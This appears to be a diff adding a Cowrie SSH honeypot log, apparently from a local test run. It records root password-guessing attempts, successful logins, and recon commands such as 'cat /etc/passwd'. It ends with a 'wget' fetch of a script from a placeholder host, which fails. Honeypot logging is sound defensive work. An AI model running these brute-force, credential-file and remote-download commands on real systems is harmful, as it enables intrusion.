@@ -1,0 +1,71 @@
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:22.648654Z", "session": "bfcd31a7c728", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:22.649054Z", "session": "bfcd31a7c728", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:22.650721Z", "session": "bfcd31a7c728", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:22.717125Z", "session": "bfcd31a7c728", "src_ip": "127.0.0.1", "username": "root", "password": "root"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:23.725513Z", "session": "bfcd31a7c728", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:23.731251Z", "session": "f8398440e140", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:23.731447Z", "session": "f8398440e140", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:23.732084Z", "session": "f8398440e140", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:23.787153Z", "session": "f8398440e140", "src_ip": "127.0.0.1", "username": "root", "password": "123456"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:24.803175Z", "session": "f8398440e140", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:24.813341Z", "session": "4a99a5827830", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:24.813600Z", "session": "4a99a5827830", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:24.814586Z", "session": "4a99a5827830", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:24.868674Z", "session": "4a99a5827830", "src_ip": "127.0.0.1", "username": "root", "password": "root"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:25.873083Z", "session": "4a99a5827830", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:25.882442Z", "session": "51b17ec06b7f", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:25.882709Z", "session": "51b17ec06b7f", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:25.883778Z", "session": "51b17ec06b7f", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:25.931608Z", "session": "51b17ec06b7f", "src_ip": "127.0.0.1", "username": "root", "password": "123456"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:26.938113Z", "session": "51b17ec06b7f", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:26.952384Z", "session": "0a38beee4141", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:26.953956Z", "session": "0a38beee4141", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:26.956269Z", "session": "0a38beee4141", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:27.006999Z", "session": "0a38beee4141", "src_ip": "127.0.0.1", "username": "root", "password": "root"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:28.009835Z", "session": "0a38beee4141", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:28.020275Z", "session": "e7a4efb5751a", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:28.020514Z", "session": "e7a4efb5751a", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:28.021475Z", "session": "e7a4efb5751a", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.failed", "timestamp": "2027-01-02T19:33:28.074068Z", "session": "e7a4efb5751a", "src_ip": "127.0.0.1", "username": "root", "password": "123456"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:29.086213Z", "session": "e7a4efb5751a", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:29.100625Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:29.100941Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:29.102130Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.success", "timestamp": "2027-01-02T19:33:29.155324Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1", "username": "root", "password": "hello123"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.158055Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.158310Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.params", "timestamp": "2027-01-02T19:33:29.161188Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.command.input", "timestamp": "2027-01-02T19:33:29.161790Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1", "input": "whoami"}
+{"eventid": "cowrie.log.closed", "timestamp": "2027-01-02T19:33:29.165012Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:29.165914Z", "session": "bd67c03640a6", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:29.171966Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:29.172116Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:29.173441Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.success", "timestamp": "2027-01-02T19:33:29.227494Z", "session": "33768c9d964d", "src_ip": "127.0.0.1", "username": "root", "password": "hello123"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.229664Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.229820Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.params", "timestamp": "2027-01-02T19:33:29.230398Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.command.input", "timestamp": "2027-01-02T19:33:29.230641Z", "session": "33768c9d964d", "src_ip": "127.0.0.1", "input": "uname -a"}
+{"eventid": "cowrie.log.closed", "timestamp": "2027-01-02T19:33:29.235701Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:29.236026Z", "session": "33768c9d964d", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:29.241585Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:29.241800Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:29.242560Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.success", "timestamp": "2027-01-02T19:33:29.292384Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1", "username": "root", "password": "hello123"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.295143Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.295349Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.params", "timestamp": "2027-01-02T19:33:29.296070Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.command.input", "timestamp": "2027-01-02T19:33:29.296289Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1", "input": "cat /etc/passwd"}
+{"eventid": "cowrie.log.closed", "timestamp": "2027-01-02T19:33:29.298008Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:29.298358Z", "session": "85a0c616c2c5", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.connect", "timestamp": "2027-01-02T19:33:29.304788Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.version", "timestamp": "2027-01-02T19:33:29.305019Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.kex", "timestamp": "2027-01-02T19:33:29.305599Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.login.success", "timestamp": "2027-01-02T19:33:29.362494Z", "session": "4b22b2573add", "src_ip": "127.0.0.1", "username": "root", "password": "hello123"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.365059Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.client.var", "timestamp": "2027-01-02T19:33:29.365306Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.params", "timestamp": "2027-01-02T19:33:29.366092Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.command.input", "timestamp": "2027-01-02T19:33:29.366315Z", "session": "4b22b2573add", "src_ip": "127.0.0.1", "input": "wget http://192.0.2.1/test.sh"}
+{"eventid": "cowrie.session.file_download.failed", "timestamp": "2027-01-02T19:33:29.367542Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.log.closed", "timestamp": "2027-01-02T19:33:29.369340Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
+{"eventid": "cowrie.session.closed", "timestamp": "2027-01-02T19:33:29.369927Z", "session": "4b22b2573add", "src_ip": "127.0.0.1"}
